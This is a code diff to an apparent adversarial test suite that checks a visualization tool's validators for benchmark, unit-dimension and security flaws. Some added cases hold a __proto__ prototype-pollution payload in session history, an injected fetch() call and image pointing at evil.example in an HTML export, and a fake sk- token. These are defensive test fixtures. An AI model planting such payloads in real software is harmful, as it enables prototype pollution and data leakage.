@@ -12,6 +12,12 @@ import { authenticate, attest } from "../review/attestation.mjs";
 import { benchmarkCases, runBenchmarks } from "../review/benchmarks.mjs";
 import { evaluateModelEquations } from "../spec/expr.mjs";
 import { validateSpec, applySpecEdit } from "../spec/schema.mjs";
+import { createSessionState, validateSession } from "../contracts/session.mjs";
+import { validateExportArtifact } from "./export-gate.mjs";
+import { compileSpecToStudio } from "../spec/compile.mjs";
+import { simModel as shippedLruModel } from "../../examples/lru-studio/model.mjs";
+import { simModel as shippedSchwarzschildModel } from "../../examples/schwarzschild/model.mjs";
+import { simulateEngine as shippedTurbofanSimulate, VARIANTS as TURBOFAN_VARIANTS } from "../../examples/turbofan/model.mjs";
 
 export const ADVERSARIAL_SCHEMA = "visualize.adversarial/1";
 
@@ -105,36 +111,13 @@ function createSignedFixture() {
   return { record, reviewers, domain, now };
 }
 
-function cleanLruModel(p) {
-  const recent = new Map();
-  let evictions = 0, hits = 0;
-  for (let i = 0; i <= p.accessStep; i++) {
-    const op = "ABCaDcEF"[i];
-    const key = op.toUpperCase();
-    if (key !== op && recent.has(key)) hits++;
-    if (key === op || recent.has(key)) recent.set(key, i);
-    if (recent.size > p.capacity) {
-      recent.delete([...recent.keys()].sort((a, b) => recent.get(a) - recent.get(b))[0]);
-      evictions++;
-    }
-  }
-  return { order: [...recent.keys()].sort((a, b) => recent.get(b) - recent.get(a)), evictions, hits };
-}
-
-function cleanSchwarzschildModel(p) {
-  return { radiusKm: Number((2.95 * p.mass).toFixed(2)) };
-}
-
-function cleanTurbofanModel(p) {
-  const table = [35, 52, 61, 68, 72, 75, 78, 80, 82, 83];
-  const fanPushPct = table[p.bypassRatio - 1];
-  return { fanPushPct, corePushPct: 100 - fanPushPct };
-}
+const shippedTurbofanModel = p => shippedTurbofanSimulate(TURBOFAN_VARIANTS.airliner, p.throttlePct, p.bypassRatio);
 
 export function runAdversarialSuite() {
   const gearSpec = loadGearSpec();
-  const gearModel = params => evaluateModelEquations(gearSpec.model.equations, params);
+  const gearModel = params => evaluateModelEquations(gearSpec.model.equations, params, gearSpec.model.constants ?? []);
   const signed = createSignedFixture();
+  const cleanSpecHtml = compileSpecToStudio(gearSpec);
 
   // 1. Verify clean baselines pass without false positives
   const baselines = [
@@ -150,9 +133,9 @@ export function runAdversarialSuite() {
     {
       id: "clean-benchmarks-all-four-pilots",
       run: () => {
-        runBenchmarks(benchmarkCases("lru-trace"), [{}], cleanLruModel);
-        runBenchmarks(benchmarkCases("schwarzschild"), [{}], cleanSchwarzschildModel);
-        runBenchmarks(benchmarkCases("turbofan-split"), [{}], cleanTurbofanModel);
+        runBenchmarks(benchmarkCases("lru-trace"), [{}], shippedLruModel);
+        runBenchmarks(benchmarkCases("schwarzschild"), [{}], shippedSchwarzschildModel);
+        runBenchmarks(benchmarkCases("turbofan-split"), [{}], shippedTurbofanModel);
         runBenchmarks(benchmarkCases("gear-pair"), [{}], gearModel);
       },
     },
@@ -256,11 +239,11 @@ export function runAdversarialSuite() {
     {
       id: "reversed-lru-recency",
       category: "benchmark",
-      description: "Reverse LRU recency order (MRU/LRU swapped)",
+      description: "Reverse LRU recency order (MRU/LRU swapped) on shipped lru-studio model",
       expectMatch: /Benchmark mismatch order/,
       expectFailure: () => {
         runBenchmarks(benchmarkCases("lru-trace"), [{}], p => {
-          const out = cleanLruModel(p);
+          const out = shippedLruModel(p);
           return { ...out, order: [...out.order].reverse() };
         });
       },
@@ -292,20 +275,20 @@ export function runAdversarialSuite() {
     {
       id: "diameter-labeled-as-radius",
       category: "benchmark",
-      description: "Report event-horizon diameter (2 * r_s) as Schwarzschild radius",
+      description: "Report event-horizon diameter (2 * r_s) as Schwarzschild radius on shipped model",
       expectMatch: /Benchmark mismatch radiusKm/,
       expectFailure: () => {
-        runBenchmarks(benchmarkCases("schwarzschild"), [{}], p => ({ radiusKm: 2 * cleanSchwarzschildModel(p).radiusKm }));
+        runBenchmarks(benchmarkCases("schwarzschild"), [{}], p => ({ radiusKm: 2 * shippedSchwarzschildModel(p).radiusKm }));
       },
     },
     {
       id: "swapped-turbofan-split",
       category: "benchmark",
-      description: "Swap fanPushPct and corePushPct in turbofan model",
+      description: "Swap fanPushPct and corePushPct on shipped turbofan model",
       expectMatch: /Benchmark mismatch fanPushPct/,
       expectFailure: () => {
         runBenchmarks(benchmarkCases("turbofan-split"), [{}], p => {
-          const out = cleanTurbofanModel(p);
+          const out = shippedTurbofanModel(p);
           return { fanPushPct: out.corePushPct, corePushPct: out.fanPushPct };
         });
       },
@@ -388,6 +371,84 @@ export function runAdversarialSuite() {
       expectFailure: () => {
         const first = applySpecEdit(gearSpec, { baseRevision: 0, op: "update_entity", id: "pinion", label: "Driver Pinion (Updated)" });
         applySpecEdit(first.spec, { baseRevision: 0, op: "update_entity", id: "pinion", label: "Conflicting Pinion" });
+      },
+    },
+    {
+      id: "literal-multiplier-unit-bypass",
+      category: "dimensional",
+      description: "Attempt to bypass declared unit check by multiplying L / t by literal 1",
+      expectMatch: /UNIT_DECLARATION_MISMATCH/,
+      expectFailure: () => {
+        const r = checkSpecDimensions({
+          parameters: [
+            { id: "L", unit: "m", min: 1, max: 10, step: 1, default: 2 },
+            { id: "t", unit: "s", min: 1, max: 10, step: 1, default: 2 },
+          ],
+          model: { equations: [{ id: "bad", unit: "m", expr: "L / t * 1" }] },
+        });
+        if (r.ok) return;
+        throw new Error(r.issues[0].code + ": " + r.issues[0].message);
+      },
+    },
+    {
+      id: "unit-scale-mismatch-ms-vs-s",
+      category: "dimensional",
+      description: "Add milliseconds directly to seconds without conversion",
+      expectMatch: /UNIT_SCALE_MISMATCH/,
+      expectFailure: () => {
+        const r = checkSpecDimensions({
+          parameters: [
+            { id: "tMs", unit: "ms", min: 10, max: 1000, step: 10, default: 500 },
+            { id: "tSec", unit: "s", min: 1, max: 10, step: 1, default: 2 },
+          ],
+          model: { equations: [{ id: "badSum", unit: "s", expr: "tMs + tSec" }] },
+        });
+        if (r.ok) return;
+        throw new Error(r.issues[0].code + ": " + r.issues[0].message);
+      },
+    },
+    {
+      id: "session-history-proto-injection",
+      category: "security",
+      description: "Inject __proto__ key inside session undo history stepCopy delta",
+      expectMatch: /Forbidden key|invalid/i,
+      expectFailure: () => {
+        const cfg = buildCleanLessonFixture();
+        const s = createSessionState(cfg, { lessonId: "adv", htmlSha256: "f".repeat(64) });
+        const crafted = JSON.parse(JSON.stringify(s));
+        crafted.revision = 1;
+        crafted.history.past = [{
+          revision: 0,
+          op: "update_step_copy",
+          summary: "Inject",
+          before: JSON.parse('{"stepCopy":{"__proto__":{"0":{"narration":"injected"}}}}'),
+          after: { stepCopy: { 0: { narration: "ok" } } },
+        }];
+        validateSession(cfg, crafted);
+      },
+    },
+    {
+      id: "export-protocol-relative-and-fetch",
+      category: "security",
+      description: "Inject protocol-relative image and remote fetch() into offline HTML export",
+      expectMatch: /EXTERNAL_NETWORK_ASSET|EXTERNAL_SCRIPT_NETWORK_CALL/,
+      expectFailure: () => {
+        const badHtml = cleanSpecHtml.replace("</body>", '<img src="//evil.example/p.png"><script>fetch("https://evil.example/x")</script></body>');
+        const receipt = validateExportArtifact(badHtml);
+        if (receipt.ok) return;
+        throw new Error(receipt.errors.map(e => e.code).join(", "));
+      },
+    },
+    {
+      id: "export-escaped-win-path-and-legacy-sk",
+      category: "security",
+      description: "Embed JSON-escaped Windows user path and legacy sk- token in offline export",
+      expectMatch: /LOCAL_PATH_LEAK|CREDENTIAL_LEAK/,
+      expectFailure: () => {
+        const badHtml = cleanSpecHtml.replace("</body>", `<!-- "C:\\\\Users\\\\alice\\\\repo" sk-${"z".repeat(48)} --></body>`);
+        const receipt = validateExportArtifact(badHtml);
+        if (receipt.ok) return;
+        throw new Error(receipt.errors.map(e => e.code).join(", "));
       },
     },
   ];
